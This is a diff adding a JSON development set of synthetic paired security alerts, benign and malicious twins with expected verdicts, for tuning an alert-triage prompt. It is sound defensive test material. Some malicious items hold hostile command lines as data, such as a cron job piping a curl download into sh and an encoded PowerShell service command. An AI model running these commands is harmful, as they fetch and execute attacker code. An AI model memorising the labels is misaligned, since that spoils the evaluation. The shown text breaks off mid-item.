@@ -1,0 +1,1276 @@
+{
+  "corpus_id": "prahari-verdict-dev-v1",
+  "version": 1,
+  "authored_at": "2026-12-24",
+  "items": 40,
+  "pairs": 20,
+  "synthetic_items": 40,
+  "sourced_items": 0,
+  "purpose": "For tuning prompts. Never report a score on it as accuracy: the prompt was written while looking at it. verdict_corpus_v1.json is the held-out set.",
+  "honesty": "Every item is hand-authored and carries is_synthetic: true.",
+  "held_out_from_the_model": [
+    "expected_disposition",
+    "decisive_evidence",
+    "benign_archetype",
+    "twin_of",
+    "pair_id"
+  ],
+  "decisions": [
+    {
+      "id": "DEV-RDS-B",
+      "pair_id": "DEV-RDS",
+      "twin_of": "DEV-RDS-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "aws_cloudtrail",
+      "rule_id": "dev-aws-rds-snapshot-shared",
+      "title": "Database snapshot shared with another account",
+      "severity": "high",
+      "expected_techniques": [
+        "T1537"
+      ],
+      "decisive_evidence": "The receiving account is the organisation's own DR account and the share is in the runbook.",
+      "evidence": {
+        "eventName": "ModifyDBSnapshotAttribute",
+        "snapshot": "orders-2026-10-01",
+        "sharedWithAccount": "333344445555",
+        "sharedAccountOwner": "same organisation, account alias corp-dr",
+        "principal": "role/dr-replication",
+        "encrypted": true,
+        "runbook": "DR-07 weekly copy",
+        "lastShareSameTarget": "7 days ago"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-RDS-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-RDS-M",
+      "pair_id": "DEV-RDS",
+      "twin_of": "DEV-RDS-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "aws_cloudtrail",
+      "rule_id": "dev-aws-rds-snapshot-shared",
+      "title": "Database snapshot shared with another account",
+      "severity": "high",
+      "expected_techniques": [
+        "T1537"
+      ],
+      "decisive_evidence": "Shared with an account outside the organisation by a user who has never done it, after encryption was removed.",
+      "evidence": {
+        "eventName": "ModifyDBSnapshotAttribute",
+        "snapshot": "orders-2026-10-01-copy",
+        "sharedWithAccount": "999988887777",
+        "sharedAccountOwner": "not in this organisation",
+        "principal": "user/contractor-7",
+        "encrypted": false,
+        "runbook": null,
+        "precedingEvent": "CopyDBSnapshot to an unencrypted copy 3 minutes earlier"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-RDS-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-LAMB-B",
+      "pair_id": "DEV-LAMB",
+      "twin_of": "DEV-LAMB-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "aws_cloudtrail",
+      "rule_id": "dev-aws-lambda-code-updated",
+      "title": "Function code updated outside a deployment window",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1525"
+      ],
+      "decisive_evidence": "The deploy role pushed a reviewed commit.",
+      "evidence": {
+        "eventName": "UpdateFunctionCode",
+        "function": "invoice-render",
+        "principal": "role/github-deploy",
+        "commit": "9c1f02e",
+        "reviewedBy": "2 approvers",
+        "sourceIp": "198.51.100.20",
+        "sourceIpOwner": "CI runner pool",
+        "environmentChanged": false
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LAMB-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "ci_service_account"
+    },
+    {
+      "id": "DEV-LAMB-M",
+      "pair_id": "DEV-LAMB",
+      "twin_of": "DEV-LAMB-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "aws_cloudtrail",
+      "rule_id": "dev-aws-lambda-code-updated",
+      "title": "Function code updated outside a deployment window",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1525"
+      ],
+      "decisive_evidence": "A developer key used from an unknown host added an outbound call and an over-broad role.",
+      "evidence": {
+        "eventName": "UpdateFunctionCode",
+        "function": "invoice-render",
+        "principal": "user/dev-old-laptop",
+        "commit": null,
+        "reviewedBy": null,
+        "sourceIp": "203.0.113.71",
+        "sourceIpOwner": "residential ISP, not seen before",
+        "newOutboundHost": "collect.example.net",
+        "roleChangedTo": "AdministratorAccess"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LAMB-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-NSG-B",
+      "pair_id": "DEV-NSG",
+      "twin_of": "DEV-NSG-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "azure_activity",
+      "rule_id": "dev-azure-nsg-any-inbound",
+      "title": "Network rule allows any source",
+      "severity": "high",
+      "expected_techniques": [
+        "T1562.007"
+      ],
+      "decisive_evidence": "An approved penetration test opened it for a fixed window and it was closed.",
+      "evidence": {
+        "operationName": "securityRules/write",
+        "port": 443,
+        "source": "Any",
+        "caller": "netops@example.com",
+        "changeTicket": "CHG-88120",
+        "ticketState": "approved, external penetration test, closes 18:00",
+        "ruleRemovedAt": "17:52 same day",
+        "attachedTo": "isolated test subnet"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-NSG-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "scanner_or_security_tooling"
+    },
+    {
+      "id": "DEV-NSG-M",
+      "pair_id": "DEV-NSG",
+      "twin_of": "DEV-NSG-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "azure_activity",
+      "rule_id": "dev-azure-nsg-any-inbound",
+      "title": "Network rule allows any source",
+      "severity": "high",
+      "expected_techniques": [
+        "T1562.007"
+      ],
+      "decisive_evidence": "Remote desktop was opened to the internet on a production subnet with no ticket and logons followed.",
+      "evidence": {
+        "operationName": "securityRules/write",
+        "port": 3389,
+        "source": "Any",
+        "caller": "svc-backup@example.com",
+        "changeTicket": null,
+        "attachedTo": "production subnet, 41 hosts",
+        "followedBy": "212 failed and 1 successful logon from 203.0.113.9 within 20 minutes"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-NSG-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-STOR-B",
+      "pair_id": "DEV-STOR",
+      "twin_of": "DEV-STOR-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "gcp_audit",
+      "rule_id": "dev-gcp-bucket-public",
+      "title": "Storage bucket made public",
+      "severity": "high",
+      "expected_techniques": [
+        "T1530"
+      ],
+      "decisive_evidence": "The bucket holds published website images and is meant to be public.",
+      "evidence": {
+        "methodName": "storage.setIamPermissions",
+        "bucket": "www-static-assets",
+        "member": "allUsers",
+        "role": "objectViewer",
+        "principalEmail": "web-release@example.com",
+        "bucketLabel": "data-class=public",
+        "objects": "images, css, fonts",
+        "peerBuckets": "3 other public website buckets"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-STOR-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-STOR-M",
+      "pair_id": "DEV-STOR",
+      "twin_of": "DEV-STOR-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "gcp_audit",
+      "rule_id": "dev-gcp-bucket-public",
+      "title": "Storage bucket made public",
+      "severity": "high",
+      "expected_techniques": [
+        "T1530"
+      ],
+      "decisive_evidence": "The bucket holds customer exports and downloads began at once.",
+      "evidence": {
+        "methodName": "storage.setIamPermissions",
+        "bucket": "customer-exports-prod",
+        "member": "allUsers",
+        "role": "objectViewer",
+        "principalEmail": "temp.analyst@example.com",
+        "bucketLabel": "data-class=restricted",
+        "objects": "customer csv exports",
+        "followedBy": "14 GB downloaded by 203.0.113.140 within an hour"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-STOR-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-K8SS-B",
+      "pair_id": "DEV-K8SS",
+      "twin_of": "DEV-K8SS-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "kubernetes_audit",
+      "rule_id": "dev-k8s-secret-list",
+      "title": "Secrets listed across namespaces",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1552.007"
+      ],
+      "decisive_evidence": "The secrets operator lists every namespace on its normal reconcile loop.",
+      "evidence": {
+        "verb": "list",
+        "resource": "secrets",
+        "user": "system:serviceaccount:platform:secrets-operator",
+        "namespaces": "all",
+        "intervalSeconds": 60,
+        "firstSeen": "214 days ago",
+        "userAgent": "secrets-operator/1.9",
+        "sourceIp": "192.0.2.14"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-K8SS-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "ci_service_account"
+    },
+    {
+      "id": "DEV-K8SS-M",
+      "pair_id": "DEV-K8SS",
+      "twin_of": "DEV-K8SS-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "cloud",
+      "vendor": "kubernetes_audit",
+      "rule_id": "dev-k8s-secret-list",
+      "title": "Secrets listed across namespaces",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1552.007"
+      ],
+      "decisive_evidence": "A web pod's account listed secrets for the first time and read the ones it found.",
+      "evidence": {
+        "verb": "list",
+        "resource": "secrets",
+        "user": "system:serviceaccount:shop:web-frontend",
+        "namespaces": "all",
+        "firstSeen": "never before today",
+        "userAgent": "curl/8.5",
+        "sourceIp": "192.0.2.77",
+        "followedBy": "get on 23 secrets including payments/db-root"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-K8SS-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-RESET-B",
+      "pair_id": "DEV-RESET",
+      "twin_of": "DEV-RESET-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "entra_id",
+      "rule_id": "dev-entra-helpdesk-reset",
+      "title": "Password and MFA reset for a user",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1098"
+      ],
+      "decisive_evidence": "The helpdesk followed the identity check and the user signed in from their usual device.",
+      "evidence": {
+        "activity": "Reset password; delete MFA method",
+        "actor": "helpdesk.anna@example.com",
+        "target": "p.osei@example.com",
+        "ticket": "INC-40321",
+        "identityVerified": "manager call back recorded",
+        "nextSignIn": "same registered laptop, usual city"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-RESET-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-RESET-M",
+      "pair_id": "DEV-RESET",
+      "twin_of": "DEV-RESET-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "entra_id",
+      "rule_id": "dev-entra-helpdesk-reset",
+      "title": "Password and MFA reset for a user",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1098"
+      ],
+      "decisive_evidence": "The reset was for an executive with no check and a new device enrolled at once.",
+      "evidence": {
+        "activity": "Reset password; delete MFA method",
+        "actor": "helpdesk.anna@example.com",
+        "target": "cfo@example.com",
+        "ticket": null,
+        "identityVerified": null,
+        "nextSignIn": "new unregistered phone, country not seen before, 2 minutes later",
+        "followedBy": "new MFA method added, mailbox rule created"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-RESET-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-LEGACY-B",
+      "pair_id": "DEV-LEGACY",
+      "twin_of": "DEV-LEGACY-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "entra_id",
+      "rule_id": "dev-entra-legacy-auth",
+      "title": "Sign-in with a legacy protocol",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1078"
+      ],
+      "decisive_evidence": "The office printer has sent mail this way for a year from inside the office.",
+      "evidence": {
+        "clientApp": "SMTP AUTH",
+        "user": "scanner-floor2@example.com",
+        "sourceIp": "198.51.100.61",
+        "sourceIpOwner": "head office",
+        "dailyCount": "30 to 50",
+        "firstSeen": "14 months ago",
+        "licensedMailbox": false
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LEGACY-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "backup_job"
+    },
+    {
+      "id": "DEV-LEGACY-M",
+      "pair_id": "DEV-LEGACY",
+      "twin_of": "DEV-LEGACY-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "entra_id",
+      "rule_id": "dev-entra-legacy-auth",
+      "title": "Sign-in with a legacy protocol",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1078"
+      ],
+      "decisive_evidence": "An employee mailbox was read over IMAP from a hosting provider after many failures.",
+      "evidence": {
+        "clientApp": "IMAP4",
+        "user": "r.mehta@example.com",
+        "sourceIp": "203.0.113.200",
+        "sourceIpOwner": "hosting provider",
+        "failuresBefore": 188,
+        "firstSeen": "first use of IMAP by this user",
+        "messagesRead": 4120
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LEGACY-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-OKFAC-B",
+      "pair_id": "DEV-OKFAC",
+      "twin_of": "DEV-OKFAC-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "okta",
+      "rule_id": "dev-okta-factor-reset",
+      "title": "All sign-in factors reset",
+      "severity": "high",
+      "expected_techniques": [
+        "T1556.006"
+      ],
+      "decisive_evidence": "The user lost their phone, the ticket says so and the reset was approved.",
+      "evidence": {
+        "eventType": "user.mfa.factor.reset_all",
+        "actor": "it.support@example.com",
+        "target": "l.nowak@example.com",
+        "ticket": "INC-51102 lost phone",
+        "approver": "line manager",
+        "reEnrolledFrom": "managed laptop, office network"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-OKFAC-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "break_glass_with_ticket"
+    },
+    {
+      "id": "DEV-OKFAC-M",
+      "pair_id": "DEV-OKFAC",
+      "twin_of": "DEV-OKFAC-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "okta",
+      "rule_id": "dev-okta-factor-reset",
+      "title": "All sign-in factors reset",
+      "severity": "high",
+      "expected_techniques": [
+        "T1556.006"
+      ],
+      "decisive_evidence": "The administrator account that did it had just signed in from an anonymiser and reset five admins.",
+      "evidence": {
+        "eventType": "user.mfa.factor.reset_all",
+        "actor": "it.support@example.com",
+        "target": "5 super administrators",
+        "ticket": null,
+        "approver": null,
+        "actorSignIn": "anonymising proxy, 6 minutes earlier",
+        "reEnrolledFrom": "203.0.113.33"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-OKFAC-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-OKPOL-B",
+      "pair_id": "DEV-OKPOL",
+      "twin_of": "DEV-OKPOL-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "okta",
+      "rule_id": "dev-okta-policy-change",
+      "title": "Sign-in policy modified",
+      "severity": "high",
+      "expected_techniques": [
+        "T1556"
+      ],
+      "decisive_evidence": "The change made the policy stricter and was made by the identity team's automation.",
+      "evidence": {
+        "eventType": "policy.rule.update",
+        "actor": "terraform-identity",
+        "change": "MFA required: every 30 days -> every sign-in",
+        "appliesTo": "all users",
+        "pullRequest": "identity-config 412, approved"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-OKPOL-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-OKPOL-M",
+      "pair_id": "DEV-OKPOL",
+      "twin_of": "DEV-OKPOL-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "identity",
+      "vendor": "okta",
+      "rule_id": "dev-okta-policy-change",
+      "title": "Sign-in policy modified",
+      "severity": "high",
+      "expected_techniques": [
+        "T1556"
+      ],
+      "decisive_evidence": "The change removed the MFA requirement for administrators.",
+      "evidence": {
+        "eventType": "policy.rule.update",
+        "actor": "j.doe@example.com",
+        "change": "MFA required: every sign-in -> not required",
+        "appliesTo": "administrators",
+        "pullRequest": null,
+        "actorSession": "new device, new country"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-OKPOL-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-SHARE-B",
+      "pair_id": "DEV-SHARE",
+      "twin_of": "DEV-SHARE-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "google_workspace",
+      "rule_id": "dev-workspace-external-share",
+      "title": "Folder shared outside the company",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1567"
+      ],
+      "decisive_evidence": "The marketing kit was shared with the contracted agency.",
+      "evidence": {
+        "eventName": "change_acl",
+        "folder": "Brand kit 2026",
+        "sharedWith": "studio@agency.example.org",
+        "agencyOnApprovedVendorList": true,
+        "files": 38,
+        "labels": "public after launch",
+        "owner": "marketing@example.com"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SHARE-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-SHARE-M",
+      "pair_id": "DEV-SHARE",
+      "twin_of": "DEV-SHARE-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "google_workspace",
+      "rule_id": "dev-workspace-external-share",
+      "title": "Folder shared outside the company",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1567"
+      ],
+      "decisive_evidence": "A leaver shared source files with their own address on their last day.",
+      "evidence": {
+        "eventName": "change_acl",
+        "folder": "Pricing models",
+        "sharedWith": "d.kim.personal@example.net",
+        "agencyOnApprovedVendorList": false,
+        "files": 611,
+        "labels": "confidential",
+        "owner": "d.kim@example.com",
+        "employmentStatus": "last working day today"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SHARE-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-DELEG-B",
+      "pair_id": "DEV-DELEG",
+      "twin_of": "DEV-DELEG-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "m365",
+      "rule_id": "dev-m365-mailbox-delegate",
+      "title": "Full access granted to a mailbox",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1098.002"
+      ],
+      "decisive_evidence": "The assistant was given access to the manager's mailbox at the manager's request.",
+      "evidence": {
+        "operation": "Add-MailboxPermission",
+        "mailbox": "director.ops@example.com",
+        "grantedTo": "assistant.ops@example.com",
+        "requestedBy": "director.ops@example.com",
+        "ticket": "REQ-7781",
+        "sameDepartment": true
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DELEG-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-DELEG-M",
+      "pair_id": "DEV-DELEG",
+      "twin_of": "DEV-DELEG-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "m365",
+      "rule_id": "dev-m365-mailbox-delegate",
+      "title": "Full access granted to a mailbox",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1098.002"
+      ],
+      "decisive_evidence": "A newly created account was given access to every finance mailbox.",
+      "evidence": {
+        "operation": "Add-MailboxPermission",
+        "mailbox": "14 finance mailboxes",
+        "grantedTo": "sync-tool2@example.com",
+        "grantedToCreated": "11 minutes earlier",
+        "requestedBy": null,
+        "ticket": null,
+        "followedBy": "search for 'invoice bank details' in each"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-DELEG-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-TOKEN-B",
+      "pair_id": "DEV-TOKEN",
+      "twin_of": "DEV-TOKEN-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "github",
+      "rule_id": "dev-github-pat-created",
+      "title": "Personal access token created",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1528"
+      ],
+      "decisive_evidence": "A developer made a short-lived read-only token on their usual machine.",
+      "evidence": {
+        "action": "personal_access_token.create",
+        "actor": "dev-sana",
+        "scopes": "read:packages",
+        "expiresInDays": 7,
+        "sourceIp": "198.51.100.18",
+        "sourceIpOwner": "office",
+        "twoFactor": true
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-TOKEN-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-TOKEN-M",
+      "pair_id": "DEV-TOKEN",
+      "twin_of": "DEV-TOKEN-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "github",
+      "rule_id": "dev-github-pat-created",
+      "title": "Personal access token created",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1528"
+      ],
+      "decisive_evidence": "A never-expiring token with full rights was made from a new address and used to clone everything.",
+      "evidence": {
+        "action": "personal_access_token.create",
+        "actor": "dev-sana",
+        "scopes": "repo, admin:org, workflow",
+        "expiresInDays": null,
+        "sourceIp": "203.0.113.55",
+        "sourceIpOwner": "VPN provider, first seen",
+        "followedBy": "git.clone on 94 private repositories in 12 minutes"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-TOKEN-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-PUBREPO-B",
+      "pair_id": "DEV-PUBREPO",
+      "twin_of": "DEV-PUBREPO-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "github",
+      "rule_id": "dev-github-repo-public",
+      "title": "Private repository made public",
+      "severity": "high",
+      "expected_techniques": [
+        "T1567.001"
+      ],
+      "decisive_evidence": "The open-source release was reviewed by legal and announced.",
+      "evidence": {
+        "action": "repo.access public",
+        "repo": "cli-tools",
+        "actor": "oss-lead",
+        "legalReview": "approved OSS-31",
+        "secretScan": "0 findings",
+        "announced": true
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-PUBREPO-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-PUBREPO-M",
+      "pair_id": "DEV-PUBREPO",
+      "twin_of": "DEV-PUBREPO-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "saas",
+      "vendor": "github",
+      "rule_id": "dev-github-repo-public",
+      "title": "Private repository made public",
+      "severity": "high",
+      "expected_techniques": [
+        "T1567.001"
+      ],
+      "decisive_evidence": "A repository with live credentials was made public by a dormant account.",
+      "evidence": {
+        "action": "repo.access public",
+        "repo": "billing-core",
+        "actor": "former-contractor",
+        "legalReview": null,
+        "secretScan": "6 live credentials",
+        "actorLastActive": "9 months ago"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-PUBREPO-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-LSASS-B",
+      "pair_id": "DEV-LSASS",
+      "twin_of": "DEV-LSASS-M",
+      "expected_disposition": "false_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "crowdstrike",
+      "rule_id": "dev-endpoint-lsass-read",
+      "title": "Process read credential memory",
+      "severity": "critical",
+      "expected_techniques": [
+        "T1003.001"
+      ],
+      "decisive_evidence": "The process is the endpoint agent itself; the rule matched its own sensor.",
+      "evidence": {
+        "process": "csfalconservice.exe",
+        "signer": "CrowdStrike, Inc., valid",
+        "path": "C:\\Program Files\\CrowdStrike\\",
+        "targetProcess": "lsass.exe",
+        "accessMask": "0x1000 query limited information",
+        "memoryBytesRead": 0,
+        "hostsWithSameEvent": "all 2,300"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LSASS-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "scanner_or_security_tooling"
+    },
+    {
+      "id": "DEV-LSASS-M",
+      "pair_id": "DEV-LSASS",
+      "twin_of": "DEV-LSASS-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "crowdstrike",
+      "rule_id": "dev-endpoint-lsass-read",
+      "title": "Process read credential memory",
+      "severity": "critical",
+      "expected_techniques": [
+        "T1003.001"
+      ],
+      "decisive_evidence": "An unsigned copy of a dump tool wrote credential memory to disk.",
+      "evidence": {
+        "process": "svch0st.exe",
+        "signer": null,
+        "path": "C:\\Users\\Public\\",
+        "targetProcess": "lsass.exe",
+        "accessMask": "0x1FFFFF full access",
+        "memoryBytesRead": 58720256,
+        "fileWritten": "C:\\Users\\Public\\d.dmp",
+        "hostsWithSameEvent": "1"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-LSASS-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-SVC-B",
+      "pair_id": "DEV-SVC",
+      "twin_of": "DEV-SVC-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "windows_security",
+      "rule_id": "dev-windows-service-installed",
+      "title": "New service installed",
+      "severity": "high",
+      "expected_techniques": [
+        "T1543.003"
+      ],
+      "decisive_evidence": "The software deployment system installed the approved printer package on many machines.",
+      "evidence": {
+        "eventId": 7045,
+        "serviceName": "PrintDeploy",
+        "imagePath": "C:\\Program Files\\PrintDeploy\\pd.exe",
+        "signer": "valid vendor signature",
+        "installedBy": "SCCM$",
+        "hosts": 340,
+        "package": "approved catalogue item"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SVC-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "admin_bulk_change"
+    },
+    {
+      "id": "DEV-SVC-M",
+      "pair_id": "DEV-SVC",
+      "twin_of": "DEV-SVC-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "windows_security",
+      "rule_id": "dev-windows-service-installed",
+      "title": "New service installed",
+      "severity": "high",
+      "expected_techniques": [
+        "T1543.003"
+      ],
+      "decisive_evidence": "A random-named service ran an encoded command on a domain controller.",
+      "evidence": {
+        "eventId": 7045,
+        "serviceName": "xkqjzvwm",
+        "imagePath": "%COMSPEC% /c powershell -enc SQBFAFgA...",
+        "signer": null,
+        "installedBy": "svc-sql",
+        "hosts": 1,
+        "hostRole": "domain controller"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-SVC-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-CRON-B",
+      "pair_id": "DEV-CRON",
+      "twin_of": "DEV-CRON-M",
+      "expected_disposition": "benign",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "linux_auditd",
+      "rule_id": "dev-linux-cron-modified",
+      "title": "Scheduled job file changed",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1053.003"
+      ],
+      "decisive_evidence": "Configuration management wrote the same file to the whole fleet.",
+      "evidence": {
+        "file": "/etc/cron.d/logrotate-app",
+        "writer": "ansible-pull",
+        "user": "root",
+        "contentChange": "rotation size 50M -> 100M",
+        "hosts": 120,
+        "changeCommit": "infra 77ab1"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-CRON-B",
+        "license": "AGPL-3.0-only"
+      },
+      "benign_archetype": "ci_service_account"
+    },
+    {
+      "id": "DEV-CRON-M",
+      "pair_id": "DEV-CRON",
+      "twin_of": "DEV-CRON-B",
+      "expected_disposition": "true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "endpoint",
+      "vendor": "linux_auditd",
+      "rule_id": "dev-linux-cron-modified",
+      "title": "Scheduled job file changed",
+      "severity": "medium",
+      "expected_techniques": [
+        "T1053.003"
+      ],
+      "decisive_evidence": "The web server's user added a job that downloads and runs a script.",
+      "evidence": {
+        "file": "/var/spool/cron/www-data",
+        "writer": "sh",
+        "user": "www-data",
+        "contentChange": "*/5 * * * * curl http://203.0.113.10/x | sh",
+        "hosts": 1,
+        "parentProcess": "nginx worker"
+      },
+      "provenance": {
+        "source": "hand-authored",
+        "source_id": "DEV-CRON-M",
+        "license": "AGPL-3.0-only"
+      }
+    },
+    {
+      "id": "DEV-SCAN-B",
+      "pair_id": "DEV-SCAN",
+      "twin_of": "DEV-SCAN-M",
+      "expected_disposition": "benign_true_positive",
+      "labelled": true,
+      "is_synthetic": true,
+      "family": "network",
+      "vendor": "palo_alto",
